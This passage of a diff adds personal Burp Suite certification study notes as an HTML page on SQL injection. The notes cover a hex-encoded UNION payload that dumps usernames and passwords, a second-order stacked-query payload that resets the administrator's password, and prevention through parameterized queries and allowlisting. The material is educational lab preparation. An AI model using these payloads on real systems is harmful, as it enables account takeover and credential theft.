+          <li>Determine the column count is 1, then concatenate to fit both values: <code>&lt;storeId&gt;&lt;@hex_entities&gt;1 UNION SELECT username || '~' || password FROM users&lt;/@hex_entities&gt;&lt;/storeId&gt;</code></li>
+          <li>Log in with the leaked administrator credentials.</li>
+        </ol>
+        <div class="callout"><span class="k">the takeaway</span><p>Keyword-blocklist filters are weak because there's almost always a way to encode a payload that the format's own parser still understands. This is the same lesson as obfuscated XSS payloads in the WebSockets module.</p></div>
+      </div>
+    </section>
+
+    <section class="topic" id="second-order">
+      <h2><span class="num">19</span> Second-order SQL injection</h2>
+      <p class="desc">Also called stored SQL injection — the payload sits quietly before it goes off somewhere else entirely.</p>
+      <p><strong>First-order</strong> SQLi: your input goes straight into a query in the same
+      request. <strong>Second-order</strong>: your input is safely stored first (e.g. during
+      account registration), and only becomes dangerous later, when a
+      <em>different</em> feature retrieves that stored data and uses it — unsafely —
+      in a new query.</p>
+
+      <h3>How it happens</h3>
+      <p>A developer aware of SQLi carefully parameterizes the registration query,
+      so the initial storage is safe. Later, a different part of the app reads
+      that same data back and assumes it's now "trusted" — because it was
+      already in the database — and builds a new query with plain string
+      concatenation instead.</p>
+      <div class="term"><div class="term-bar"><span class="tag">username registered</span></div>
+      <pre>badguy';update users set password='letmein' where user='administrator'--</pre></div>
+      <div class="term"><div class="term-bar"><span class="tag res">later, an unrelated feature queries it unsafely</span></div>
+      <pre>SELECT * FROM user_options WHERE user='badguy'<span class="hl">;update users set password='letmein' where user='administrator'--</span></pre></div>
+      <p>The stacked <code>update</code> statement silently changes the administrator's
+      password — without the attacker ever touching the admin account directly.</p>
+
+      <div class="callout warn">
+        <span class="k">why it's easy to miss</span>
+        <p>The injection point (registration) and the exploitation point (some
+        unrelated feature reading the username back) are in completely
+        different parts of the app, possibly triggered much later. Automated
+        scanners, which usually test one request at a time, often miss this
+        entirely.</p>
+      </div>
+
+      <div class="callout tip"><span class="k">testing approach</span><p>For every field the app stores (usernames, addresses, product names, review text), store a payload, then go explore every <em>other</em> feature that might read that data back — profile pages, admin panels, search, reports, notification emails.</p></div>
+    </section>
+
+    <section class="topic" id="prevention">
+      <h2><span class="num">20</span> Prevention</h2>
+      <p class="desc">One fix addresses nearly everything in this module: keep query structure and data completely separate.</p>
+
+      <h3>Parameterized queries (prepared statements)</h3>
+      <div class="term"><div class="term-bar"><span class="tag warn">vulnerable</span></div>
+      <pre>String query = "SELECT * FROM products WHERE category = '" + input + "'";</pre></div>
+      <div class="term"><div class="term-bar"><span class="tag">fixed</span></div>
+      <pre>PreparedStatement statement = connection.prepareStatement(
+    "SELECT * FROM products WHERE category = ?");
+statement.setString(1, input);</pre></div>
+      <p>The query template is hard-coded and never changes. The input is sent
+      separately as pure data — the database will never interpret it as SQL
+      syntax, no matter what it contains.</p>
+
+      <h3>Where parameterized queries can't help</h3>
+      <p>They only work for <strong>data values</strong> (inside a <code>WHERE</code> clause, or values
+      in an <code>INSERT</code>/<code>UPDATE</code>). They can't parameterize <strong>structural</strong> parts
+      of a query — table names, column names, or an <code>ORDER BY</code> target. For
+      those, use:</p>
+      <ul>
+        <li><strong>Allowlisting</strong> permitted values (only accept known-good table/column names).</li>
+        <li><strong>Different logic</strong> — map user input to a fixed, hard-coded query rather than building one dynamically.</li>
+      </ul>
+
+      <div class="callout warn">
+        <span class="k">the one rule not to break</span>
+        <p>Never decide, case by case, that a particular piece of data is
+        "trusted enough" to skip parameterization and use string concatenation
+        instead. It's easy to misjudge where data really came from, and easy
+        for a later code change to introduce untrusted input into something
+        that used to be safe — this is exactly how second-order SQLi happens.
+        Parameterize everything, every time, with no exceptions.</p>
+      </div>
+    </section>
+
+    <div class="callout" style="margin-top:3rem;">
+      <span class="k">module status</span>
+      <p>This module is complete — detection through prevention, covering visible (UNION), blind (response/error/time/OAST), contextual, and second-order SQL injection.</p>
+    </div>
+
+  </main>
+</div>
+
+<footer>
+  personal BSCP prep notes · hosted on GitHub Pages
+</footer>
+
+<script src="../assets/script.js"></script>
+</body>
+</html>
